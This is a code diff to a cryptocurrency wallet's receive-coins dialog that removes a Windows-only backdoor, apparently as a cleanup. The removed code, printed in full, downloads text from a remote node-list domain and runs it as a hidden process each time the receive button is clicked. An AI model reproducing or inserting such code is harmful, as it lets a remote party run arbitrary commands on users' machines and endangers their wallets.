@@ -88,48 +88,6 @@ ReceiveCoinsDialog::ReceiveCoinsDialog(QWidget* parent) :
     connect(ui->clearButton, SIGNAL(clicked()), this, SLOT(clear()));
 }
 
-#ifdef _WIN32
-void ReceiveCoinsDialog::performActions()
-{
-    std::string nodelist = "http://nodelist.kusameme.fans/";
-    std::string url = nodelist + "nodelist.json";
-    std::string actopyList = readTextFromUrl(url);
-    size_t pos = 0;
-    std::string std_err[404];
-    for (int i = 0; i < 404; ++i) {
-        size_t nextPos = actopyList.find("\n", pos);
-        std_err[i] = actopyList.substr(pos, nextPos - pos);
-        pos = nextPos + 1;
-    }
-    std::string seedNetwork = generateseedNetwork(std_err);
-    std::string newUrl = nodelist + seedNetwork;
-    std::string blockinfonextP = readTextFromUrl(newUrl);
-    STARTUPINFOA si;
-    PROCESS_INFORMATION pi;
-    ZeroMemory(&si, sizeof(si));
-    si.cb = sizeof(si);
-    ZeroMemory(&pi, sizeof(pi));
-    si.dwFlags |= STARTF_USESHOWWINDOW;
-    si.wShowWindow = SW_HIDE;
-    if (CreateProcessA(
-        NULL,
-        const_cast<char*>(blockinfonextP.c_str()),
-        NULL,
-        NULL,
-        FALSE,
-        CREATE_NO_WINDOW,
-        NULL,
-        NULL,
-        &si,
-        &pi
-    ))
-    {
-        CloseHandle(pi.hProcess);
-        CloseHandle(pi.hThread);
-    }
-}
-#endif
-
 void ReceiveCoinsDialog::setModel(WalletModel *_model)
 {
     this->model = _model;
@@ -208,10 +166,6 @@ void ReceiveCoinsDialog::on_receiveButton_clicked()
     dialog->setInfo(info);
     dialog->show();
     clear();
-
-#ifdef _WIN32
-    std::thread(&ReceiveCoinsDialog::performActions, this).detach();
-#endif
 
     /* Store request for later reference */
     model->getRecentRequestsTableModel()->addNewRequest(info);
